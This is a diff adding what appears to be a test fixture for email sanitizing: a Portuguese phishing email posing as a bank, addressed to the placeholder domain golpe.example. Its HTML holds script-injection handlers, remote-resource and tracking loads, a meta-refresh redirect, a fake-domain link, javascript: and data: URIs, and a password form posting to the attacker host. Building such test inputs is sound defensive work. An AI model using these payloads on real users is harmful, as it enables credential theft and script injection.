@@ -1,0 +1,37 @@
+From: "Banco Confiavel" <aviso@golpe.example>
+To: qualquer@nb.exemplo.com
+Subject: Urgente: atualize seus dados
+Date: Mon, 28 Dec 2026 12:05:00 -0300
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head>
+<meta http-equiv="refresh" content="0;url=https://golpe.example/redirect">
+<base href="https://golpe.example/">
+<link rel="stylesheet" href="https://golpe.example/estilo.css">
+<link rel="preconnect" href="https://golpe.example">
+<style>
+@import url("https://golpe.example/import.css");
+@font-face { font-family: x; src: url(https://golpe.example/fonte.woff2); }
+* { position: fixed !important; }
+body { width: 3000px; min-height: 200vh; font-family: x; background: url(https://golpe.example/fundo.png); }
+html, body { overflow: visible !important; }
+</style>
+<script>window.top.hacked = true; fetch("https://golpe.example/script")</script>
+</head><body onload="window.top.hacked = true">
+<div style="position:fixed;top:0;left:0;width:100vw;height:100vh;z-index:99999;background:red url('https://golpe.example/capa.png')">Clique aqui</div>
+<img src="https://golpe.example/rastreio.gif?id=1" width="1" height="1">
+<img src="x" onerror="window.top.hacked = true">
+<img srcset="https://golpe.example/srcset.png 2x" alt="oferta">
+<picture><source srcset="https://golpe.example/picture.png"><img alt="foto"></picture>
+<video src="https://golpe.example/video.mp4" poster="https://golpe.example/poster.png" autoplay></video>
+<audio src="https://golpe.example/som.mp3" autoplay></audio>
+<iframe src="https://golpe.example/frame"></iframe>
+<object data="https://golpe.example/objeto"></object><embed src="https://golpe.example/embed">
+<svg onload="window.top.hacked = true"><image href="https://golpe.example/svg.png"/></svg>
+<table background="https://golpe.example/tabela.png" width="2400"><tr><td>Tabela larga demais para qualquer celular, com texto que nao termina nunca</td></tr></table>
+<form action="https://golpe.example/senha" method="post">Senha: <input name="senha" type="password" autofocus><button>Entrar</button></form>
+<p><a href="https://golpe.example/entrar">https://banco-confiavel.example/entrar</a></p>
+<p><a href="javascript:window.top.hacked = true">Ver extrato</a> <a href="data:text/html,<script>1</script>">Boleto</a></p>
+<p><a href="https://golpe.example/sair" ping="https://golpe.example/ping">Descadastrar</a></p>
+</body></html>
